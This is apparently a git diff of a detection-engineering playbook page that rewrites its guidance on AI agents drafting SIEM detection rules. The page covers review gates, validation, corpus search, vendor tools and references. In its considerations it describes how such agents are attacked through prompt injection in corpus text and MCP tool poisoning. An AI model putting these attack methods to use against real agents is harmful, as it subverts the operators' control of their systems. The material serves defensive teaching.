+- **Draft, never merge.** Every output is a draft PR behind a checklist (corpus searched, schema checked, retrospective query run, fixtures attached, license recorded). The PR is refused if any item is missing.
+- **Do not run malware to validate.** Simulate the telemetry the rule keys on (issue the API call in a lab account; write the registry value; run a renamed copy of a system binary with the flagged arguments). Real samples belong in a detonation range operated by people.
+- **Keep write tools out of the reading context.** The authoring agent reads untrusted CTI and corpus text. If the same context holds write tools and private data, it has all three legs of the lethal trifecta (PRACTITIONER-OPINION, 2025-06-16, [Simon Willison](https://simonwillison.net/2025/jun/16/the-lethal-trifecta/)). Separate the reader from the PR writer and pass only structured output between them.
+- **Rate limits shape the loop.** Free tiers are sized for a human: cache corpus results per technique for a run, batch searches, and run the internal index locally.
+- **Protocol churn.** The MCP specification revision of 2026-07-28 removed protocol-level sessions and deprecated the HTTP+SSE transport with a 12-month window ([changelog](https://modelcontextprotocol.io/specification/2026-07-28/changelog)); pin client versions and test after every server upgrade ([Pillar 6](../../prerequisites/06-agent-infrastructure.md)).
+- **Benign sets decide the false-positive rate.** "A detection earns its false-positive rate by staying calm when benign traffic looks like an attack" (PRACTITIONER-OPINION, 2026-07-22, [Detection Engineering Weekly 164](https://www.detectionengineering.net/p/dew-164-your-benign-set-stinks-openai)). The retrospective query over production data is the benign set; synthetic benign data alone has not earned anything.
+- **Use pySigma for mechanical conversion.** Where a backend exists, conversion is deterministic. The model drafts only where logic must be designed or a construct has no equivalent.
 
 ## Dependencies
 
-- LLM API access with sufficient context window for rule generation (4K-8K tokens per generation)
-- Platform-specific query validators/parsers for syntax checking
-- pySigma for mechanical translations (use LLM only when pySigma cannot handle the translation)
-- [UC-18: Rule Quality Assessment](18-rule-quality-assessment.md) -- Run quality assessment on generated rules before deployment
-- Target platform field schema documentation
+- Detection-as-code, CI, provenance schema ([Pillar 2](../../prerequisites/02-process-maturity.md)).
+- Agent identity, scoped credentials, MCP governance ([Pillar 6](../../prerequisites/06-agent-infrastructure.md)).
+- [UC-18: Detection Review Gate](18-rule-quality-assessment.md) -- every draft passes it.
+- [UC-26: Continuous Detection Validation](26-continuous-detection-validation.md) -- fixtures and emulation.
+- [UC-35: Threat-Informed Detection Backlog](../strategic/35-threat-landscape-to-detection-backlog.md) -- where requests come from.
 
 ## Complexity Assessment
 
 | Dimension | Rating | Notes |
 |---|---|---|
-| Data engineering | Medium | Requires curated few-shot examples per target format, platform field schemas, and a post-generation validation pipeline. |
-| AI/ML complexity | Medium-High | Prompt engineering must handle diverse input types (CTI text, CVE advisories, technique descriptions). Generated output must be syntactically valid in the target query language -- a higher bar than free-text generation. Multi-variant generation adds prompt complexity. |
-| Integration effort | Medium | Output feeds into existing rule management workflows (Git PR, SIEM API, rule staging environment). Syntax validation integration per platform adds effort. |
-| Overall | **Medium-High** | The LLM prompting is moderately complex, and the validation/review pipeline around it requires significant engineering. The main challenge is ensuring generated rules are high-quality enough that human review is refinement, not rewriting. |
+| Data engineering | Medium | Indexing the internal corpus and wiring read-only SIEM access are the real work; public corpus tools are ready-made. |
+| AI/ML complexity | Medium | Agentic loop with tool use; the overlap-verdict and validation-interpretation prompts are the hard parts. |
+| Integration effort | Medium | MCP client configuration, key scoping, PR automation, validator hooks. |
+| Overall | **Medium** | Cheap to start with a hosted corpus and a read key; expensive to operate carelessly (write tools, unpinned skills, unreviewed merges). |
 
 ## Real-World Considerations
 
-- **Analyst trust and adoption**: Detection engineers may distrust AI-generated rules initially. Start with a collaborative workflow: the LLM generates a draft, the engineer refines it. Track time savings (e.g., "average rule creation time reduced from 45 minutes to 15 minutes including review"). Concrete metrics build trust.
-- **Quality variance**: LLM output quality varies by technique complexity and query language. Rules for well-documented techniques with clear observable patterns (process creation, file writes) are higher quality than rules for abstract techniques (T1027 Obfuscated Files or Information) where the detection approach is ambiguous.
-- **False sense of coverage**: Generating 50 rules from a CTI report does not mean you have good coverage. Generated rules may be superficial, covering only the most obvious procedure variant. Quality assessment (UC-18) must be applied to generated rules.
-- **Model capability evolution**: As LLMs improve at code generation, rule generation quality will improve. Build the validation and review pipeline now so that better models slot in seamlessly.
-- **Prompt injection risk**: If using CTI reports from untrusted sources as input, be aware that adversary-crafted CTI could contain prompt injection attempts. Sanitize inputs and validate outputs independently.
-- **Intellectual property**: Understand your organization's policy on using AI-generated code in production security tooling. Some organizations require disclosure; others restrict it. Generated rules should carry metadata indicating AI generation.
-- **Cost**: Rule generation is a low-volume, high-value use case. Generating 10-20 rules per week costs pennies. The cost constraint is human review time, not LLM API costs.
-
-- **Benchmark methodology (CTI-REALM, Mar 2026)**: Microsoft published [CTI-REALM](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/), the first public end-to-end benchmark for AI-driven detection rule generation. It scores agents on the full workflow: read CTI report → identify techniques → explore telemetry → iterate KQL → emit Sigma + KQL. 37 reports across Linux/AKS/Azure scenarios. Top model (Claude Opus 4.6 era) achieved 0.624–0.685; cloud detections were materially harder than Linux (0.282 vs. 0.585). Two key findings: more reasoning isn't always better, and the cloud-detection gap reveals real-world limits of current models. Use CTI-REALM as a methodology reference for your own validation harness; build a CTI-REALM-style golden set on your environment's actual rule generation tasks.
-
-- **Bundle tests with the generated rule (Panther pattern)**: [Panther's AI Detection Builder](https://siliconangle.com/2026/03/19/panther-rolls-ai-soc-platform-agents-learn-improve-time/) (GA March 2026) generates the rule and the unit tests in the same GitHub PR with mandatory human review before merge. This is the strongest version of the rule-generation pattern: every generated rule arrives with synthesized true-positive and false-positive test cases that gate merge. Combine UC-19 with [UC-23](23-synthetic-detection-testing-data.md) (synthetic test data generation) and [UC-26](26-continuous-detection-validation.md) (atomic-test validation) to operationalize.
-
-- **Healthy skepticism context**: Florian Roth (SigmaHQ founder) [published a critical perspective](https://www.linkedin.com/in/floroth/) in late 2025 on LLMs writing detection rules, arguing that the easy cases produce false confidence and the hard cases produce subtly broken rules. Worth reading as a counter-balance to vendor enthusiasm. The honest framing: UC-19 accelerates the routine cases (well-documented techniques, structured CTI inputs) but does not replace senior detection engineering judgment for novel or complex detection design.
-
-- **Vendor commoditization context (2026)**: Splunk Detection Builder Agent (Alpha Mar 2026), Personalized SPL Generator, Panther AI Detection Builder (GA Mar 2026), Sublime Security ADÉ (Autonomous Detection Engineer for email), CardinalOps TI-Ops, SOC Prime Uncoder AI v2, LimaCharlie agentic MDR pipeline, Sigma Assistant — all are productized 2026 implementations with overlapping capability. Build-vs-buy: vendor-native is faster for single-platform; UC-19 here remains valuable for multi-platform output (Sigma + multiple SIEMs from one input), rigorous validation harness integration, and provenance tracking ([UC-31](31-detection-content-provenance.md)).
-
-- **Provenance requirement**: Every AI-generated rule must carry provenance metadata identifying it as AI-generated, the model used, the prompt version, the human reviewer, and the validation harness pass. This is a non-negotiable requirement for compliance-sensitive environments and a prerequisite for [UC-31 (Detection Content Provenance & Supply Chain Integrity)](31-detection-content-provenance.md).
-
-**September 2026 update.** The vendor loops converged on preview-before-save: Elastic's AI rule creation (9.4, ES\|QL only) runs the generated query against live data and shows the results before the rule exists; Splunk's Detection Builder agent (alpha) drafts but cannot save, clone, or change status; Panther delivers rules as pull requests with generated tests. The practitioner loops converged on search-before-create and a draft-only gate: Haag's pipeline refuses to open a pull request until the corpus was searched, atomics ran or telemetry was simulated, and the SIEM validated the draft (2026-02-02); LimaCharlie puts a validation gate between every stage and a fresh model instance in review. Florian Roth's August 2026 position is the frame for all of it: drafting and evidence collection are good targets for autonomy, enforcement is not, and defenders pay for every false positive. [UC-34](34-corpus-grounded-detection-engineering.md) is the tool layer that makes the corpus search, the schema check, and the retrospective query part of this use case rather than optional extras; [UC-36](36-attack-detection-strategy-remapping.md) supplies ATT&CK Analytics as specifications for rules that do not exist yet.
-**Benign sets decide the false-positive rate.** "A detection earns its false-positive rate by staying calm when benign traffic looks like an attack" (Waldrep, Detection Engineering Weekly 164, 2026-07-22). Generated rules validated only against synthetic benign data have not earned anything; source the benign set from production.
+- **Prompt injection arrives through the corpus.** Rule descriptions, references, false-positive notes, and threat reports flow straight into the model's context. OWASP's tool-poisoning guidance notes that tool descriptions are vetted at connection time but tool responses go into context unchecked ([OWASP](https://community.owasp.org/attacks/MCP_Tool_Poisoning)). The MCPTox benchmark cited by the CSA reports a 36.5% average attack success rate across twenty models (OBSERVED research, 2026-07-01, [CSA](https://labs.cloudsecurityalliance.org/research/csa-research-note-mcp-tool-poisoning-auto-execution-20260701/)). Treat every corpus string as data.
+- **A corpus hit is a candidate, not coverage.** Detection Explorer reported an average quality score of 61 out of 100, roughly 1,500 fabricated default severities in one source, and 1,209 rules in another without ATT&CK mappings (repo text, 2026-09; not re-verified 2026-12-30). A technique counted as "covered" because one public rule mentions it says nothing about your telemetry. Pair every coverage claim with modality, quality, data-source checks, and your own inventory.
+- **Licenses follow the rule.** The agent carries `source_rule_url` and license into the draft; the reviewer checks it.
+- **Single maintainers.** Both community corpus services are run by one person each, best effort, no SLA. Pin API versions, cache what you depend on, and keep the local index working when the hosted one is down.
+- **Skills are a supply chain.** Agent skills and plugins ship alongside MCP servers and are executable instructions pulled from the internet. Pin, review, and inventory them as code ([UC-25](25-ai-agent-mcp-detection.md)).
+- **The constraint is review time, not API cost.** Generation is cheap; cap open agent PRs at reviewer capacity ([UC-18](18-rule-quality-assessment.md)).
+- **Do not over-trust the routine cases.** The loop accelerates well-documented behaviors with clear telemetry. Novel or abstract techniques (obfuscation in general, cloud control-plane chains) still need senior design; CTI-REALM's cloud gap is the measured version of that warning.
 
 ## Related Use Cases
 
-- [UC-17: Rule Comparison and Gap Analysis](17-rule-comparison-and-gap-analysis.md) -- Identified coverage gaps become generation targets. The gap analysis says "we have no rule for T1003.003 NTDS.dit extraction"; rule generation produces the candidate.
-- [UC-18: Rule Quality Assessment](18-rule-quality-assessment.md) -- All generated rules should be assessed for quality before deployment. This catches LLM-generated rules that are syntactically correct but semantically weak.
-- [UC-15: LLM Investigation Guide Generation](15-llm-investigation-guide-generation.md) -- Generate investigation guides alongside new rules for a complete detection package.
-- [UC-16: Observable Artifact Extraction](16-observable-artifact-extraction.md) -- Extract observables from generated rules to verify they match the intended detection scope.
-- [UC-23: Synthetic Detection Testing Data Generation](23-synthetic-detection-testing-data.md) -- Generated rules need test data. UC-23 produces labeled synthetic events (true positives, false positives, evasion variants) to validate that generated rules fire correctly before deployment.
-- [UC-24: Cross-SIEM Rule Migration & Semantic Translation](24-cross-siem-rule-migration.md) -- For source rules with no native equivalent in the target platform, UC-24's translation step shares prompt engineering with UC-19's generation step.
-- [UC-25: AI Agent & MCP Activity Detection](25-ai-agent-mcp-detection.md) -- UC-19's generation patterns apply directly to writing detections for the new AI-agent attack surface.
-- [UC-26: Continuous Detection Validation](26-continuous-detection-validation.md) -- Validates generated rules against real attack execution, not just synthetic data.
-- [UC-31: Detection Content Provenance & Supply Chain Integrity](31-detection-content-provenance.md) -- AI-generated rules must carry full provenance metadata.
-- [UC-34: Corpus-Grounded Detection Engineering via MCP](34-corpus-grounded-detection-engineering.md) -- search-before-create, validation interpretation, draft PR.
-- [UC-36: ATT&CK Detection Strategy and Analytic Re-mapping](36-attack-detection-strategy-remapping.md) -- Analytics as rule specifications.
-- [UC-35: Threat Landscape to Detection Backlog](../strategic/35-threat-landscape-to-detection-backlog.md) -- where the "what to build" items come from.
+- [UC-18: Detection Review Gate for AI-Era Content](18-rule-quality-assessment.md) -- gates every draft; consumes the grounding report and provenance.
+- [UC-15: Investigation Guide Generation](15-llm-investigation-guide-generation.md) -- guide generated in the same PR.
+- [UC-26: Continuous Detection Validation](26-continuous-detection-validation.md) -- executes fixtures and emulation.
+- [UC-35: Threat-Informed Detection Backlog](../strategic/35-threat-landscape-to-detection-backlog.md) -- supplies prioritized requests; uses the same corpus trending endpoints.
+- [UC-36: ATT&CK Detection Strategy Re-mapping](36-attack-detection-strategy-remapping.md) -- Analytics as specifications; the same overlap method against an Analytic.
+- [UC-37: Exposure-Window Compensating Detection](37-exposure-window-compensating-detection.md) -- the hours-scale lane for unpatched exposure that reuses this loop.
+- [UC-25: AI Agent, MCP, and Coding-Agent Activity Detection](25-ai-agent-mcp-detection.md) -- the authoring agent is itself a monitored principal; its MCP servers and skills belong in the inventory.
 
 ## References
 
-- [pySigma](https://github.com/SigmaHQ/pySigma) -- Deterministic Sigma rule conversion; use for mechanical translations before resorting to LLM.
-- [Sigma Rule Specification](https://sigmahq.io/sigma-specification/) -- Rule format reference for Sigma generation.
-- [LOLBAS Project](https://lolbas-project.github.io/) -- Living Off the Land Binaries reference, useful context for LOLBin-based detection generation.
-- [Elastic Detection Rules](https://github.com/elastic/detection-rules) -- Reference rules in Elastic format for few-shot examples.
-- [Splunk Security Content](https://github.com/splunk/security_content) -- Reference rules in Splunk format for few-shot examples.
-- [MITRE ATT&CK](https://attack.mitre.org/) -- Technique descriptions as generation inputs.
-- [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) -- Atomic tests for techniques; useful for validating generated rules against known test procedures.
-- Microsoft Security Blog, [CTI-REALM Benchmark (Mar 2026)](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/) -- The reference public benchmark for end-to-end agentic rule generation
-- arXiv, [RulePilot — LLM Agent for SPL/KQL Rule Writing and Conversion](https://arxiv.org/html/2511.12224)
-- Panther, [AI SOC Platform GA — AI Detection Builder with PR-based test bundling](https://siliconangle.com/2026/03/19/panther-rolls-ai-soc-platform-agents-learn-improve-time/)
-- Splunk, [Detection Studio + Detection Builder Agent](https://www.splunk.com/en_us/blog/security/from-reactive-to-agentic-with-enterprise-security-at-rsac-2026.html)
-- Sublime Security, [ADÉ — Autonomous Detection Engineer](https://www.msspalert.com/news/sublime-security-unveils-ai-agent-to-cut-email-threat-detection-from-weeks-to-hours)
-- SOC Prime, [Uncoder AI v2](https://socprime.com/blog/uncoder-ai-automates-cross-language-rule-translation-with-hybrid-ai/)
-- LimaCharlie, [Agentic MDR Pipeline — daily rule writing across customer tenants](https://limacharlie.io/blog/agentic-mdr-pipeline-detection-engineering-at-scale)
-- SigmaHQ, [Sigma Assistant project](https://github.com/SigmaHQ/sigma) — OpenAI-assisted Title/Description generation
+- CTID, [SigmaGen](https://ctid.mitre.org/events/apac-2025/07%20-%20SigmaGen.pdf) (APAC 2025) (OBSERVED research)
+- Microsoft, [CTI-REALM](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/) (2026-03-20) (OBSERVED research)
+- arXiv, [AVDA: MCP-grounded detection generation](https://arxiv.org/html/2603.25930v2) (FSE Companion 2026, 2026-03) (OBSERVED research)
+- arXiv, [Dynamic Threat Detection Agent](https://arxiv.org/html/2605.20896v1) (Microsoft Research, 2026-05) (VENDOR-CLAIM)
+- Elastic Security Labs, [Supercharge your SOC](https://www.elastic.co/security-labs/supercharge-your-soc) (2026-03-24); [ES|QL detection rules from plain English](https://www.elastic.co/security-labs/blog/ai-esql-detection-rule-creation) (2026-05-04); [agent skills](https://github.com/elastic/agent-skills) (VENDOR-CLAIM)
+- Elastic Security Labs, [CyberStrikeAI AWS CloudTrail intrusion](https://www.elastic.co/security-labs/threat-command/cyberstrikeai-aws-cloudtrail-intrusion) (2026-11-13) (OBSERVED); [Agentic offensive frameworks detection](https://www.elastic.co/security-labs/threat-command/agentic-offensive-frameworks-detection-artex) (2026-11-13) (VENDOR-CLAIM)
+- Elastic, [Automatic Migration with AI Rule Translation](https://www.elastic.co/blog/automatic-migration-ai-rule-translation) (VENDOR-CLAIM)
+- Michael Haag, [Security Detections MCP](https://github.com/MHaggis/Security-Detections-MCP), [hosted service](https://detect.michaelhaag.org/), [workflow lessons](https://raw.githubusercontent.com/MHaggis/Security-Detections-MCP/main/.cursor/agents/WORKFLOW-LESSONS.md) (2026-02-02)
+- Detection Explorer, [API documentation](https://detectionexplorer.io/api/docs), [methodology](https://detectionexplorer.io/api/v1/methodology), [source](https://github.com/InfoSecJay/threat-detection-explorer)
+- Kyrre Wahl Kongsgard, [End-to-end detection validation with Claude Code plugins](https://blog.cauchy.org/blog/detection-validation/) (2026-07)
+- Panther, [AI detection engineering](https://panther.com/blog/ai-detection-engineering) (2026-05-27) (VENDOR-CLAIM)
+- GTIG, [Agentic threat activity crosses a significant threshold](https://cloud.google.com/blog/topics/threat-intelligence/agentic-threat-activity-crosses-a-significant-threshold) (2026-11-16) (OBSERVED)
+- MCP, [2026-07-28 specification changelog](https://modelcontextprotocol.io/specification/2026-07-28/changelog); OWASP, [MCP Tool Poisoning](https://community.owasp.org/attacks/MCP_Tool_Poisoning); CSA, [MCP tool poisoning research note](https://labs.cloudsecurityalliance.org/research/csa-research-note-mcp-tool-poisoning-auto-execution-20260701/) (2026-07-01)
+- SigmaHQ, [Detection Rule License](https://github.com/SigmaHQ/Detection-Rule-License); Elastic, [License 2.0](https://github.com/elastic/detection-rules/blob/main/LICENSE.txt)
+- [pySigma](https://github.com/SigmaHQ/pySigma); [elastic/detection-rules](https://github.com/elastic/detection-rules); [MITRE ATT&CK](https://attack.mitre.org/); [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team)
+
+## Changelog
+
+- 2026-12-30: Rewritten and retitled from "Detection Rule Generation". Absorbed UC-17 (Rule Comparison and Gap Analysis: the semantic overlap verdict; ATT&CK gap analysis moved to UC-36, CTI alignment to UC-35) and UC-34 (Corpus-Grounded Detection Engineering via MCP: search-before-create loop, tool allow-list, grounding report, operating lessons). Added a note retiring UC-24 (Cross-SIEM Rule Migration) as vendor commodity. Replaced Splunk and EQL-to-SPL examples with an Elastic EQL rule, ES|QL validation query, and grounding report. Removed an unsourced late-2025 attribution to Florian Roth, the undated vendor list, named-EDR MCP servers, and a practitioner's employer name. Added AVDA, Elastic coding-agent skills evidence, PoC verification, fingerprint expiry, lethal-trifecta separation, Maturity Placement, and dated evidence.
